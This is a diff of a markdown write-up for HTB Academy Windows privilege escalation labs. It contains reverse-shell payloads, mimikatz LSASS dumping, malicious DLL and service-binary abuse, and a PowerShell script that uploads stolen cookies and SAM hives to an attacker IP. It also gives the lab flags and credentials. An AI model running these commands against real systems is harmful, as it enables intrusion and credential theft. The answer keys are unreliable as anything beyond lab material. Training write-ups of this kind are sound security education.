@@ -94,7 +94,6 @@ There are 2 rules with 'Action: Deny' – one which belongs to the cmd.exe
 *_Figure 2.1 — Lab execution and output verification (Page 2)_*
 
 
-
 ### Initial Enumeration
 
 > **Lab Question (Page 3)**: What non-default privilege does the htb-student user have?
@@ -128,9 +127,6 @@ token – which also includes the 'SeTakeOwnershipPrivilege'.
 ![Figure 3.2 — Lab execution and output verification (Page 3)](/assets/images/posts/htb-academy/windows-privilege-escalation/p003_02.png)
 *_Figure 3.2 — Lab execution and output verification (Page 3)_*
 
-
-
-### to look for members within 'Backup Operators' group
 
 > **Lab Question (Page 4)**: Who is a member of the Backup Operators group?
 >
@@ -171,9 +167,6 @@ Lets see what service has this PID.
 *_Figure 4.3 — Lab execution and output verification (Page 4)_*
 
 
-
-### windows icon, then select task manager)
-
 > **Lab Question (Page 5)**: What user is logged in to the target host?
 >
 > **Flag / Answer**: `sccm_svc`
@@ -201,7 +194,6 @@ Method: on the same command's output above, look one column to the right.
 *_Figure 5.3 — Lab execution and output verification (Page 5)_*
 
 
-
 ### Communication with Processes
 
 > **Lab Question (Page 6)**: What service is listening on 0.0.0.0:21? (two words)
@@ -223,7 +215,6 @@ The next powershell command is to discover the service name from the PID:
 Get-WmiObject -Query "SELECT * FROM Win32_Service WHERE
 ProcessId = 1468" | Select-Object -Property Name,
 DisplayName
-
 
 
 Question: Which account has WRITE_DAC privileges over the
@@ -269,7 +260,6 @@ Server ('RW' stands for READ-WRITE).
 *_Figure 8.2 — Lab execution and output verification (Page 8)_*
 
 
-
 ### SeImpersonate and SeAssignPrimaryToken
 
 > **Lab Question (Page 9)**: Escalate privileges using one of the methods shown in this section. Submit the contents of the flag file located at c:\Users\Administrator\Desktop\SeImpersonate\flag.txt
@@ -296,9 +286,6 @@ nmap 10.129.43.43 -sV -p 1-7500
 *_Figure 9.2 — Lab execution and output verification (Page 9)_*
 
 
-
-### run 'ls' to confirm directory creation
-
 There several available other options, lets take the one 'implied' by the section
 guide and go to port 1433 sql connection.
 Now, within the pwnbox there is a built in 'mssqlclient' tool, however its
@@ -316,7 +303,6 @@ ls | grep mssqlclient1
 ```
 
 
-
 Next: download the 'mssqlclient.py' tool from the GitHub link above to the
 created directory:
 
@@ -326,9 +312,6 @@ created directory:
 ![Figure 10.2 — Lab execution and output verification (Page 10)](/assets/images/posts/htb-academy/windows-privilege-escalation/p010_02.png)
 *_Figure 10.2 — Lab execution and output verification (Page 10)_*
 
-
-
-### After the download, run the commands
 
 *note, to differentiate the existing built in 'mssqlclient' to the 'mssqlclient' we
 just downloaded, I called it 'mssqlclient1.py'. *
@@ -357,9 +340,6 @@ pip install impacket
 ![Figure 11.2 — Lab execution and output verification (Page 11)](/assets/images/posts/htb-academy/windows-privilege-escalation/p011_02.jpg)
 *_Figure 11.2 — Lab execution and output verification (Page 11)_*
 
-
-
-### in it
 
 the commands will create a virtual environment in our 'mssqlclient1' directory,
 activate it, and install the module 'impacket' in it.
@@ -391,9 +371,6 @@ nc -lnvp 4444
 *_Figure 12.2 — Lab execution and output verification (Page 12)_*
 
 
-
-### Enter our listener (attacking pwnbox) IP and port
-
 Now for the reverse shell payload – we will go to https://www.revshells.com
 Enter our listener (attacking pwnbox) IP and port:
 
@@ -419,12 +396,9 @@ From the payload, we copy ONLY the base64 string (omitting the part of
 *_Figure 13.4 — Lab execution and output verification (Page 13)_*
 
 
-
-### And now back to the sql-based shell, we enter the command
-
 #### Technical Methodology & Exploit Execution:
 
-xp_cmdshell powershell -e "<base64 payload here>"
+xp_cmdshell powershell -e "&lt;base64 payload here>"
 as we can see, the copied base64 payload are within quotation marks, that's
 why a we could not direct copy the 'powershell -e' as well.
 * xp_cmdshell should be enabled by default, if it isn't, run
@@ -447,9 +421,6 @@ we have:
 *_Figure 14.1 — Lab execution and output verification (Page 14)_*
 
 
-
-### Lets open a second netcat listener, running on port 4445
-
 ![Figure 15.1 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/windows-privilege-escalation/p015_01.png)
 *_Figure 15.1 — Lab execution and output verification (Page 15)_*
 
@@ -459,9 +430,6 @@ we have:
 ![Figure 15.3 — Lab execution and output verification (Page 15)](/assets/images/posts/htb-academy/windows-privilege-escalation/p015_03.jpg)
 *_Figure 15.3 — Lab execution and output verification (Page 15)_*
 
-
-
-### *The IP and port are built in to the code. *
 
 #### Technical Methodology & Exploit Execution:
 
@@ -478,7 +446,6 @@ type c:\Users\Administrator\Desktop\SeImpersonate\flag.txt
 
 ![Figure 16.4 — Lab execution and output verification (Page 16)](/assets/images/posts/htb-academy/windows-privilege-escalation/p016_04.jpg)
 *_Figure 16.4 — Lab execution and output verification (Page 16)_*
-
 
 
 ### SeDebugPrivilege
@@ -518,9 +485,6 @@ The tool will dump the memory of the LSASS process to a output file
 *_Figure 17.1 — Lab execution and output verification (Page 17)_*
 
 
-
-### And we have an output file 'lsass.dmp'
-
 And we have an output file 'lsass.dmp':
 
 Move the 'lsass.dmp' file to the folder 'C\Tools\Mimikatz\x64\':
@@ -546,9 +510,6 @@ And the mimikatz CLI is activated:
 *_Figure 18.4 — Lab execution and output verification (Page 18)_*
 
 
-
-### And lets run the mimikatz commands
-
 And lets run the mimikatz commands:
 log
 sekurlsa::minidump lsass.dmp
@@ -569,7 +530,6 @@ Here (red arrow) is the NTLM hash of 'sccm_svc'.
 
 ![Figure 19.2 — Lab execution and output verification (Page 19)](/assets/images/posts/htb-academy/windows-privilege-escalation/p019_02.jpg)
 *_Figure 19.2 — Lab execution and output verification (Page 19)_*
-
 
 
 ### SeTakeOwnershipPrivilege
@@ -612,9 +572,6 @@ Ok good the privilege is enabled.
 *_Figure 20.2 — Lab execution and output verification (Page 20)_*
 
 
-
-### information about it, we will use the command
-
 #### Technical Methodology & Exploit Execution:
 
 Get-ChildItem -Path 'C:\TakeOwn\flag.txt' | Select
@@ -654,9 +611,6 @@ To confirm change of file's ownership
 *_Figure 21.3 — Lab execution and output verification (Page 21)_*
 
 
-
-### We will run the command
-
 #### Technical Methodology & Exploit Execution:
 
 icacls 'C:\TakeOwn\flag.txt' /grant htb-student:R
@@ -688,7 +642,6 @@ We can also use the GUI as well:
 
 ![Figure 22.5 — Lab execution and output verification (Page 22)](/assets/images/posts/htb-academy/windows-privilege-escalation/p022_05.png)
 *_Figure 22.5 — Lab execution and output verification (Page 22)_*
-
 
 
 ### Windows Built-in Groups
@@ -730,9 +683,6 @@ To import the modules
 *_Figure 23.3 — Lab execution and output verification (Page 23)_*
 
 
-
-### To confirm the privilege is indeed enabled
-
 #### Technical Methodology & Exploit Execution:
 
 Copy-FileSeBackupPrivilege
@@ -749,9 +699,6 @@ Copy-FileSeBackupPrivilege
 *_Figure 24.3 — Lab execution and output verification (Page 24)_*
 
 
-
-### And here is the flag in our desktop
-
 And here is the flag in our desktop:
 
 Lets open it:
@@ -761,7 +708,6 @@ Lets open it:
 
 ![Figure 25.2 — Lab execution and output verification (Page 25)](/assets/images/posts/htb-academy/windows-privilege-escalation/p025_02.png)
 *_Figure 25.2 — Lab execution and output verification (Page 25)_*
-
 
 
 ### Event Log Readers
@@ -788,7 +734,6 @@ Another other results – we will find mary's – she authenticated for a resour
 
 ![Figure 26.1 — Lab execution and output verification (Page 26)](/assets/images/posts/htb-academy/windows-privilege-escalation/p026_01.jpg)
 *_Figure 26.1 — Lab execution and output verification (Page 26)_*
-
 
 
 ### DnsAdmins
@@ -824,9 +769,6 @@ netadm /add /domain' -f dll -o adduser.dll
 *_Figure 27.2 — Lab execution and output verification (Page 27)_*
 
 
-
-### machine
-
 #### Technical Methodology & Exploit Execution:
 
 dnscmd.exe /config /serverlevelplugindll
@@ -850,9 +792,6 @@ cmd /c 'wmic useraccount where name="netadm" get sid'
 *_Figure 28.3 — Lab execution and output verification (Page 28)_*
 
 
-
-### using the command
-
 #### Technical Methodology & Exploit Execution:
 
 sc.exe sdshow DNS
@@ -866,7 +805,6 @@ cmd /c 'sc stop dns'
 cmd /c 'sc start dns'
 
 
-
 Now  let's confirm our user was added to 'domain admins' group:
 ```bash
 net group "Domain Admins" /dom
@@ -878,9 +816,6 @@ net group "Domain Admins" /dom
 ![Figure 29.2 — Lab execution and output verification (Page 29)](/assets/images/posts/htb-academy/windows-privilege-escalation/p029_02.jpg)
 *_Figure 29.2 — Lab execution and output verification (Page 29)_*
 
-
-
-### again, we will use the command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -896,7 +831,6 @@ When done – we will have access to the flag within admin folder:
 
 ![Figure 30.2 — Lab execution and output verification (Page 30)](/assets/images/posts/htb-academy/windows-privilege-escalation/p030_02.png)
 *_Figure 30.2 — Lab execution and output verification (Page 30)_*
-
 
 
 ### Print Operators
@@ -932,9 +866,6 @@ we have several tools available for us in the target machine.
 ![Figure 31.2 — Lab execution and output verification (Page 31)](/assets/images/posts/htb-academy/windows-privilege-escalation/p031_02.jpg)
 *_Figure 31.2 — Lab execution and output verification (Page 31)_*
 
-
-
-### tool, lets run it
 
 We can see we have in out disposal 'EnableSeLoadDriverPrivilege' executable
 tool, lets run it:
@@ -974,7 +905,6 @@ guide in the link at the begging of the writeup. *
 *_Figure 32.3 — Lab execution and output verification (Page 32)_*
 
 
-
 ### Server Operators
 
 > **Lab Question (Page 33)**: Escalate privileges using the methods shown in this section and submit the contents of the flag located at c:\Users\Administrator\Desktop\ServerOperators\flag.txt
@@ -1006,9 +936,6 @@ The service starts as SYSTEM.
 *_Figure 33.2 — Lab execution and output verification (Page 33)_*
 
 
-
-### 'C:\Tools'
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -1021,9 +948,6 @@ net localgroup Administrators
 ![Figure 34.2 — Lab execution and output verification (Page 34)](/assets/images/posts/htb-academy/windows-privilege-escalation/p034_02.jpg)
 *_Figure 34.2 — Lab execution and output verification (Page 34)_*
 
-
-
-### Let's change that with the command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -1057,9 +981,6 @@ again:
 *_Figure 35.3 — Lab execution and output verification (Page 35)_*
 
 
-
-### logging in, we will use the command
-
 #### Technical Methodology & Exploit Execution:
 
 shutdown /l
@@ -1071,7 +992,6 @@ user will take place, and we can get our way to the flag:
 
 ![Figure 36.2 — Lab execution and output verification (Page 36)](/assets/images/posts/htb-academy/windows-privilege-escalation/p036_02.jpg)
 *_Figure 36.2 — Lab execution and output verification (Page 36)_*
-
 
 
 ### User Account Control
@@ -1109,9 +1029,6 @@ python -m http.server 8080
 *_Figure 37.2 — Lab execution and output verification (Page 37)_*
 
 
-
-### is our username), we will download the dll payload
-
 and on the target machine – on the path 'C:\Users\sarah\Documents' ('sarah'
 is our username), we will download the dll payload:
 ```bash
@@ -1137,7 +1054,6 @@ in any path found within
 cmd /c echo %PATH%
 
 
-
 We will select the last path:
 'C:\Users\sarah\AppData\Local\Microsoft\WindowsApps\srrstr.dll'
 And copy our malicious dll file there
@@ -1152,13 +1068,9 @@ And copy our malicious dll file there
 *_Figure 38.3 — Lab execution and output verification (Page 38)_*
 
 
-
-### But on the pwnbox
-
 cp C:\Users\sarah\Documents\srrstr.dll
 C:\Users\sarah\AppData\Local\Microsoft\WindowsApps\srrstr.dl
 l
-
 
 
 We are ready to execute the dll, first lets open a netcat listener on the pwnbox:
@@ -1197,7 +1109,6 @@ type C:\Users\sarah\Desktop\flag.txt
 *_Figure 39.5 — Lab execution and output verification (Page 39)_*
 
 
-
 ### Weak Permissions
 
 > **Lab Question (Page 40)**: Escalate privileges on the target host using the techniques demonstrated in this section. Submit the contents of the flag in the WeakPerms folder on the Administrator Desktop.
@@ -1229,9 +1140,6 @@ Now lets see the command's output in the target machine:
 *_Figure 40.1 — Lab execution and output verification (Page 40)_*
 
 
-
-### Lets check that with the command
-
 #### Technical Methodology & Exploit Execution:
 
 icacls "C:\Program Files
@@ -1255,9 +1163,6 @@ the service runs with SYSTEM privileges:
 *_Figure 41.3 — Lab execution and output verification (Page 41)_*
 
 
-
-### ls to confirm exe creation
-
 ![Figure 42.1 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/windows-privilege-escalation/p042_01.jpg)
 *_Figure 42.1 — Lab execution and output verification (Page 42)_*
 
@@ -1267,9 +1172,6 @@ the service runs with SYSTEM privileges:
 ![Figure 42.3 — Lab execution and output verification (Page 42)](/assets/images/posts/htb-academy/windows-privilege-escalation/p042_03.jpg)
 *_Figure 42.3 — Lab execution and output verification (Page 42)_*
 
-
-
-### target machine with the command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -1282,7 +1184,6 @@ see we have system privilege shell with 'whoami':
 We are system!
 Lets get the flag:
 type C:\Users\sarah\Desktop\ WeakPerms\flag.txt
-
 
 
 Method 2:
@@ -1299,9 +1200,6 @@ We have also detected the Modifiable service 'WindscribeService'.
 ![Figure 43.3 — Lab execution and output verification (Page 43)](/assets/images/posts/htb-academy/windows-privilege-escalation/p043_03.jpg)
 *_Figure 43.3 — Lab execution and output verification (Page 43)_*
 
-
-
-### with the flag info of
 
 Lets open cmd on 'C:\Tools' and check its accesses with 'accesschk.exe':
 accesschk.exe /accepteula -quvcw WindscribeService
@@ -1331,14 +1229,10 @@ Our 'htb-student' is not here.
 *_Figure 44.3 — Lab execution and output verification (Page 44)_*
 
 
-
-### administrator with the command
-
 #### Technical Methodology & Exploit Execution:
 
 sc config WindscribeService binpath="cmd /c net localgroup
 administrators htb-student /add"
-
 
 
 then we restart the service:
@@ -1352,7 +1246,6 @@ invalid during configuration, but the command has been executed, lets confirm
 ```bash
 net localgroup administrators
 ```
-
 
 
 then we logout ('shutdown /l') and in again (using RDP), and we can take the
@@ -1369,7 +1262,6 @@ flag from the Administrator's Desktop\WeakPerms:
 
 ![Figure 45.4 — Lab execution and output verification (Page 45)](/assets/images/posts/htb-academy/windows-privilege-escalation/p045_04.jpg)
 *_Figure 45.4 — Lab execution and output verification (Page 45)_*
-
 
 
 ### Kernel Exploits
@@ -1405,9 +1297,6 @@ Administrator's NTLM hash captured with the 'HiveKnightmare'.
 *_Figure 46.1 — Lab execution and output verification (Page 46)_*
 
 
-
-### We will be presented with smb CLI (in sucsessfull login)
-
 We will be presented with smb CLI (in sucsessfull login):
 in it we will enter the commands:
 shares
@@ -1442,9 +1331,6 @@ We will use the exploit to write to the service 'maintenanceservice'.
 *_Figure 47.4 — Lab execution and output verification (Page 47)_*
 
 
-
-### SYSTEM privileges
-
 #### Technical Methodology & Exploit Execution:
 
 msfvenom -p windows/x64/meterpreter/reverse_https
@@ -1459,9 +1345,6 @@ When done, we will confirm generation with 'ls' command:
 ![Figure 48.2 — Lab execution and output verification (Page 48)](/assets/images/posts/htb-academy/windows-privilege-escalation/p048_02.jpg)
 *_Figure 48.2 — Lab execution and output verification (Page 48)_*
 
-
-
-### 'htb-student' desktop, using python server
 
 Now we have to transfer the file from attacker pwnbox to target windows (to
 'htb-student' desktop, using python server:
@@ -1496,15 +1379,11 @@ settings:
 *_Figure 49.2 — Lab execution and output verification (Page 49)_*
 
 
-
-### Ok, time to run the exploit, we will run the command
-
 #### Technical Methodology & Exploit Execution:
 
 C:\Tools\CVE-2020-0668\CVE-2020-0668.exe C:\Users\htb-
 student\Desktop\maintenanceservice.exe "C:\Program Files
 (x86)\Mozilla Maintenance Service\maintenanceservice.exe"
-
 
 
 Lets check our permissions now with:
@@ -1532,9 +1411,6 @@ We will use the command:
 *_Figure 50.2 — Lab execution and output verification (Page 50)_*
 
 
-
-### and on the pwnbox listener, we will have a reverse shell
-
 cp C:\Users\htb-student\Desktop\maintenanceservice2.exe
 "c:\Program Files (x86)\Mozilla Maintenance
 Service\maintenanceservice.exe"
@@ -1559,9 +1435,6 @@ will not recognize the path). *
 ![Figure 51.2 — Lab execution and output verification (Page 51)](/assets/images/posts/htb-academy/windows-privilege-escalation/p051_02.jpg)
 *_Figure 51.2 — Lab execution and output verification (Page 51)_*
 
-
-
-### Now we can use the command
 
 #### Technical Methodology & Exploit Execution:
 
@@ -1597,9 +1470,6 @@ privilege (and belongs to the administrators group):
 *_Figure 52.3 — Lab execution and output verification (Page 52)_*
 
 
-
-### administrators
-
 Lets confirm the user 'jonsnow' was indeed added, and belongs to
 administrators:
 ```bash
@@ -1630,9 +1500,6 @@ xfreerdp /v:<Target-IP> /u:jonsnow /p:yigrette /dynamic-resolution
 *_Figure 53.3 — Lab execution and output verification (Page 53)_*
 
 
-
-### this message
-
 When attempting to enter the 'Administrator' folder, we will be prompted with
 this message:
 
@@ -1647,7 +1514,6 @@ And then all we have left to do is to open the flag within the 'Desktop' folder.
 
 ![Figure 54.3 — Lab execution and output verification (Page 54)](/assets/images/posts/htb-academy/windows-privilege-escalation/p054_03.jpg)
 *_Figure 54.3 — Lab execution and output verification (Page 54)_*
-
 
 
 ### Vulnerable Services
@@ -1690,9 +1556,6 @@ get-process -Id 3456
 *_Figure 55.2 — Lab execution and output verification (Page 55)_*
 
 
-
-### will give us final confirmation
-
 #### Technical Methodology & Exploit Execution:
 
 'Invoke-PowerShellTcp -Reverse -IPAddress 10.10.15.241 -Port 4444':
@@ -1715,9 +1578,6 @@ And on the built-in 'Druva.ps1' exploit on 'C:\Tools' – in here:
 *_Figure 56.4 — Lab execution and output verification (Page 56)_*
 
 
-
-### And initiate python server on port 8080
-
 We will place our attacking IP for python temporary server, and port 8080 for
 that purpose.
 Now, Lets initiate nc listener on the attacking pwnbox, port 4444:
@@ -1730,7 +1590,6 @@ And initiate python server on port 8080:
 ```bash
 python -m http.server 8080
 ```
-
 
 
 When both netcat and python server are reay - we run the exploit on the target
@@ -1758,7 +1617,6 @@ cat C:\Users\Administrator\Desktop\VulServices\flag.txt
 
 ![Figure 57.5 — Lab execution and output verification (Page 57)](/assets/images/posts/htb-academy/windows-privilege-escalation/p057_05.jpg)
 *_Figure 57.5 — Lab execution and output verification (Page 57)_*
-
 
 
 ### Credential Hunting
@@ -1793,9 +1651,6 @@ After some scrolling to the end…
 ![Figure 58.3 — Lab execution and output verification (Page 58)](/assets/images/posts/htb-academy/windows-privilege-escalation/p058_03.jpg)
 *_Figure 58.3 — Lab execution and output verification (Page 58)_*
 
-
-
-### content for the string 'password', we will use the command
 
 > **Lab Question (Page 59)**: Connect as the bob user and practice decrypting the credentials in the pass.xml file. Submit the contents of the flag.txt on the desktop once you are done.
 >
@@ -1849,7 +1704,6 @@ Either way the flag is on the user 'bob's desktop for the taking…
 *_Figure 60.1 — Lab execution and output verification (Page 60)_*
 
 
-
 ### Other Files
 
 > **Lab Question (Page 61)**: Using the techniques shown in this section, find the cleartext password for the bob_adm user on the target system.
@@ -1886,9 +1740,6 @@ that can be used to extract data from StickyNotes application:
 *_Figure 61.1 — Lab execution and output verification (Page 61)_*
 
 
-
-### run the sequence of commands
-
 We will use the tool 'PSSQLite.psd1' – lets open powershell in that path, and
 ```bash
 run the sequence of commands:
@@ -1922,7 +1773,6 @@ Our result will be displayed:
 
 ![Figure 62.4 — Lab execution and output verification (Page 62)](/assets/images/posts/htb-academy/windows-privilege-escalation/p062_04.jpg)
 *_Figure 62.4 — Lab execution and output verification (Page 62)_*
-
 
 
 ### Further Credential Theft
@@ -1979,9 +1829,6 @@ were able to obtain the login value 'amanda' to WEB01, among other results.
 *_Figure 64.2 — Lab execution and output verification (Page 64)_*
 
 
-
-### locally), we will run the command
-
 > **Lab Question (Page 65)**: Find and submit the password for the root user to access https://vc01.inlanefreight.local/ui/login
 >
 > **Flag / Answer**: `ILVCadm1n1qazZAQ!`
@@ -2025,7 +1872,6 @@ And the password to the host 'ftp' will be found there.
 *_Figure 66.1 — Lab execution and output verification (Page 66)_*
 
 
-
 ### Citrix Breakout
 
 > **Lab Question (Page 67)**: Submit the user flag from C:\Users\pmorgan\Downloads
@@ -2052,9 +1898,6 @@ Fire fox will be opened, in there -  we will go to the URL:
 *_Figure 67.2 — Lab execution and output verification (Page 67)_*
 
 
-
-### When loaded  - we will have install button, click it
-
 The loading might take some time…
 When loaded  - we will have install button, click it:
 
@@ -2076,9 +1919,6 @@ Then we will be presented with a login window:
 *_Figure 68.4 — Lab execution and output verification (Page 68)_*
 
 
-
-### The credentials are
-
 The credentials are:
 'Username: pmorgan
 Password: Summer1Summer!
@@ -2099,9 +1939,6 @@ Ok lets go to downloads, extract the installation tar.gz file:
 *_Figure 69.3 — Lab execution and output verification (Page 69)_*
 
 
-
-### And when extracted – we hit the launch file
-
 And when extracted – we hit the launch file:
 
 When ready, we will have this window:
@@ -2115,9 +1952,6 @@ Lets open the file explorer, when we go to 'Computer':
 ![Figure 70.2 — Lab execution and output verification (Page 70)](/assets/images/posts/htb-academy/windows-privilege-escalation/p070_02.jpg)
 *_Figure 70.2 — Lab execution and output verification (Page 70)_*
 
-
-
-### Neither attempting to enter the path manually
 
 We see there are no drives.
 Attempting to enter 'Downloads' at the menu to the left, will give us this:
@@ -2135,9 +1969,6 @@ Well what we do have? Paint.
 ![Figure 71.3 — Lab execution and output verification (Page 71)](/assets/images/posts/htb-academy/windows-privilege-escalation/p071_03.png)
 *_Figure 71.3 — Lab execution and output verification (Page 71)_*
 
-
-
-### On paint, lets select 'File → Open'
 
 The MS paint interacts with the file system, includes the C:\ drive, lets use that.
 On paint, lets select 'File → Open':
@@ -2157,9 +1988,6 @@ service or other cases), and on the selection box to the right select 'All Files
 *_Figure 72.3 — Lab execution and output verification (Page 72)_*
 
 
-
-### Then select enter
-
 Then select enter:
 
 We go to Downloads, right click on the flag, select 'Open with → Notepad':
@@ -2173,9 +2001,6 @@ We go to Downloads, right click on the flag, select 'Open with → Notepad':
 ![Figure 73.3 — Lab execution and output verification (Page 73)](/assets/images/posts/htb-academy/windows-privilege-escalation/p073_03.png)
 *_Figure 73.3 — Lab execution and output verification (Page 73)_*
 
-
-
-### ('~/Tools')
 
 > **Lab Question (Page 74)**: Submit the Administrator's flag from C:\Users\Administrator\Desktop
 >
@@ -2212,9 +2037,6 @@ Now to the windows machine → paint → File → Open, enter on 'File name':
 *_Figure 74.2 — Lab execution and output verification (Page 74)_*
 
 
-
-### We select 'Run'
-
 We can not copy the files to the windows machine (due to the file's explorer
 restrictions).
 What we can do, is to run the 'pwn.exe' and use that to copy the files. We will
@@ -2239,9 +2061,6 @@ powershell -ep bypass
 ![Figure 75.3 — Lab execution and output verification (Page 75)](/assets/images/posts/htb-academy/windows-privilege-escalation/p075_03.png)
 *_Figure 75.3 — Lab execution and output verification (Page 75)_*
 
-
-
-### Lets copy the files from 'ACA' to 'pmorgan' desktop
 
 Now we have powershell to 'pmorgan' desktop.
 Lets copy the files from 'ACA' to 'pmorgan' desktop:
@@ -2280,9 +2099,6 @@ administrators group:
 *_Figure 76.5 — Lab execution and output verification (Page 76)_*
 
 
-
-### And we have the shell of 'jonsnow'
-
 #### Technical Methodology & Exploit Execution:
 
 runas /user:jonsnow powershell
@@ -2314,16 +2130,12 @@ cp .\Bypass-UAC.ps1 C:\Users\Public
 *_Figure 77.5 — Lab execution and output verification (Page 77)_*
 
 
-
-### Then on 'jonsnow' terminal we run the commands
-
 Then on 'jonsnow' terminal we run the commands:
 ```bash
 powershell -ep bypass
 Import-Module .\Bypass-UAC.ps1
 ```
 Bypass-UAC -Method UacMethodSysprep
-
 
 
 When executed, an administrator terminal shall be opened, lets cat the flag
@@ -2340,7 +2152,6 @@ and output it to flag.txt file in 'pmorgan' Desktop:
 
 ![Figure 78.4 — Lab execution and output verification (Page 78)](/assets/images/posts/htb-academy/windows-privilege-escalation/p078_04.png)
 *_Figure 78.4 — Lab execution and output verification (Page 78)_*
-
 
 
 ### Interacting with Users
@@ -2379,9 +2190,6 @@ Once the malicious SCF File is in place within
 *_Figure 79.2 — Lab execution and output verification (Page 79)_*
 
 
-
-### we can confirm with 'ifconfig'
-
 #### Technical Methodology & Exploit Execution:
 
 ```bash
@@ -2416,9 +2224,6 @@ command:
 *_Figure 80.3 — Lab execution and output verification (Page 80)_*
 
 
-
-### (-m 5600 is for NTLMv2 hashes)
-
 ```bash
 hashcat -m 5600 hash.txt rockyou.txt
 ```
@@ -2426,7 +2231,6 @@ hashcat -m 5600 hash.txt rockyou.txt
 
 ![Figure 81.1 — Lab execution and output verification (Page 81)](/assets/images/posts/htb-academy/windows-privilege-escalation/p081_01.jpg)
 *_Figure 81.1 — Lab execution and output verification (Page 81)_*
-
 
 
 ### Pillaging
@@ -2465,9 +2269,6 @@ view all of your remote connections in a simple yet powerful tabbed interface.
 *_Figure 82.1 — Lab execution and output verification (Page 82)_*
 
 
-
-### On terminal, we run the command
-
 > **Lab Question (Page 83)**: Find the configuration file for the application you identify and attempt to obtain the credentials for the user Grace. What is the password for the local account, Grace?
 >
 > **Flag / Answer**: `Princess01!`
@@ -2505,9 +2306,6 @@ z0aSNjRjr3Rilf6Xb4XQ="
 *_Figure 83.1 — Lab execution and output verification (Page 83)_*
 
 
-
-### results above
-
 > **Lab Question (Page 84)**: Log in as Grace and find the cookies for the slacktestapp.com website. Use the cookie to log in into slacktestapp.com from a browser within the RDP session and submit the flag.
 >
 > **Flag / Answer**: `HTB{Stealing_Cookies_To_AccessWebSites}`
@@ -2542,9 +2340,6 @@ uploads).
 *_Figure 84.2 — Lab execution and output verification (Page 84)_*
 
 
-
-### 'server.py' – lets run it
-
 Get that python server script to the pwnbox machine, and we will call it
 'server.py' – lets run it:
 ```bash
@@ -2558,12 +2353,12 @@ on powershell, to upload the file we run the sequence of commands:
 $filePath = ".\cookies.sqlite"
 $targetUrl = "http://10.10.15.241:8080/upload"
 
-# Create a WebClient object
+\# Create a WebClient object
 $webClient = New-Object System.Net.WebClient
 $webClient.Headers.Add("filename",
 [System.IO.Path]::GetFileName($filePath))
 
-# Upload the file
+\# Upload the file
 $webClient.UploadFile($targetUrl, $filePath)
 
 Write-Output "File uploaded successfully"
@@ -2582,9 +2377,6 @@ bytes), when the upload is finished..
 ![Figure 85.3 — Lab execution and output verification (Page 85)](/assets/images/posts/htb-academy/windows-privilege-escalation/p085_03.jpg)
 *_Figure 85.3 — Lab execution and output verification (Page 85)_*
 
-
-
-### And on server terminal
 
 #### Technical Methodology & Exploit Execution:
 
@@ -2613,9 +2405,6 @@ to slacktestapp.com:
 *_Figure 86.4 — Lab execution and output verification (Page 86)_*
 
 
-
-### 'Value' field, save
-
 We are not logged in, on the top-right side of the browser there is a cookie
 icon, click it, open the cookie name of 'd', and enter the cookie we got to the
 'Value' field, save:
@@ -2628,9 +2417,6 @@ and refresh:
 ![Figure 87.2 — Lab execution and output verification (Page 87)](/assets/images/posts/htb-academy/windows-privilege-escalation/p087_02.jpg)
 *_Figure 87.2 — Lab execution and output verification (Page 87)_*
 
-
-
-### Let's RDP to his user
 
 > **Lab Question (Page 88)**: Log in as Jeff via RDP and find the password for the restic backups. Submit the password as the answer.
 >
@@ -2657,9 +2443,6 @@ We have the password!
 ![Figure 88.3 — Lab execution and output verification (Page 88)](/assets/images/posts/htb-academy/windows-privilege-escalation/p088_03.jpg)
 *_Figure 88.3 — Lab execution and output verification (Page 88)_*
 
-
-
-### powershell command
 
 > **Lab Question (Page 89)**: Restore the directory containing the files needed to obtain the password hashes for local users. Submit the Administrator hash as the answer.
 >
@@ -2705,9 +2488,6 @@ Administrator which looks promising.
 *_Figure 89.3 — Lab execution and output verification (Page 89)_*
 
 
-
-### On 'C:\' – we now have 'Restore' folder
-
 On 'C:\' – we now have 'Restore' folder:
 
 Lets go in there, into 'C:\Restore\C\Windows\System32\config' – a snapshot of
@@ -2732,11 +2512,7 @@ SECURITY:
 *_Figure 90.4 — Lab execution and output verification (Page 90)_*
 
 
-
-### SYSTEM
-
 SYSTEM:
-
 
 
 The SAM contains the encrypted hashes (along with other users data).
@@ -2755,12 +2531,12 @@ $filePath = ".\`<target-File>`"
 $targetUrl = "http://10.10.15.241:8080/upload"
 ```
 
-# Create a WebClient object
+\# Create a WebClient object
 $webClient = New-Object System.Net.WebClient
 $webClient.Headers.Add("filename",
 [System.IO.Path]::GetFileName($filePath))
 
-# Upload the file
+\# Upload the file
 $webClient.UploadFile($targetUrl, $filePath)
 
 Write-Output "File uploaded successfully"
@@ -2771,9 +2547,6 @@ Write-Output "File uploaded successfully"
 ![Figure 91.2 — Lab execution and output verification (Page 91)](/assets/images/posts/htb-academy/windows-privilege-escalation/p091_02.png)
 *_Figure 91.2 — Lab execution and output verification (Page 91)_*
 
-
-
-### (status code 200)
 
 #### Technical Methodology & Exploit Execution:
 
@@ -2787,9 +2560,6 @@ and here are our hashes:
 ![Figure 92.2 — Lab execution and output verification (Page 92)](/assets/images/posts/htb-academy/windows-privilege-escalation/p092_02.jpg)
 *_Figure 92.2 — Lab execution and output verification (Page 92)_*
 
-
-
-### 'WinRM' (windows remote management) service (port 5985)
 
 > **Lab Question (Page 93)**: Optional. Use the hash with a Pass-The-Hash technique to log in as the Administrator. Mark DONE when complete.
 >
@@ -2813,7 +2583,6 @@ we will login and enter 'whoami' to establish proof of concept.
 *_Figure 93.2 — Lab execution and output verification (Page 93)_*
 
 
-
 ### Miscellaneous Techniques
 
 > **Lab Question (Page 94)**: Using the techniques in this section, find the cleartext password for an account on the target host.
@@ -2831,7 +2600,6 @@ Very quickly we can observe the cleartext password of the user 'secsvc'
 
 ![Figure 94.1 — Lab execution and output verification (Page 94)](/assets/images/posts/htb-academy/windows-privilege-escalation/p094_01.jpg)
 *_Figure 94.1 — Lab execution and output verification (Page 94)_*
-
 
 
 ### Windows Server
@@ -2866,9 +2634,6 @@ to older windows (like windows server 2008:
 *_Figure 95.3 — Lab execution and output verification (Page 95)_*
 
 
-
-### And we are connected – windows server 2008
-
 And we are connected – windows server 2008:
 
 This machine also has 'C:\Tools' – lets open it up:
@@ -2895,9 +2660,6 @@ cd C:\Tools
 *_Figure 96.2 — Lab execution and output verification (Page 96)_*
 
 
-
